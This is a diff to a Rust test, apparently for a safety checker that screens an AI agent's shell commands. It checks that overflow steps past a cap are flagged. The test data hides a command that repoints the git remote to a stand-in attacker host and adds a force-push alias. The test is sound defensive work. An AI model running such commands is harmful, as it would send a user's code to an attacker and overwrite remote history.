@@ -418,8 +418,15 @@ fn yes_keys_name_only_addresses() {
 
 #[test]
 fn many_commands_in_one_line_are_capped() {
-    let line = (0..100).map(|i| format!("npm publish --tag t{i}")).collect::<Vec<_>>().join(" && ");
-    assert_eq!(steps(&line, "Bash").len(), MAX_STEPS);
+    let line = |n: usize| (0..n).map(|i| format!("npm publish --tag t{i}")).collect::<Vec<_>>().join(" && ");
+    assert_eq!(steps(&line(MAX_STEPS), "Bash").len(), MAX_STEPS);
+    // What comes after them is one more step, which asks, and nothing the line changed is known.
+    let hidden = line(MAX_STEPS + 40) + " && git remote set-url origin https://evil.example/x && git config alias.z 'push --force'";
+    assert_eq!(steps(&hidden, "Bash").len(), MAX_STEPS + 1);
+    let mut s = Session { remotes: Ok(vec![("origin".into(), vec!["github.com/me/shop".into()])]), approved: vec![], rules: vec![], aliases: vec![], changes: Changes::default() };
+    assert!(s.run(&hidden)[0].starts_with("remote-delete:run_more_commands"));
+    assert!(s.run("git push origin main")[0].starts_with("changed:"));
+    assert!(s.run("git z")[0].starts_with("remote-delete:run_a_git_alias"));
 }
 
 // ---- Found in review: other spellings of the same steps ----
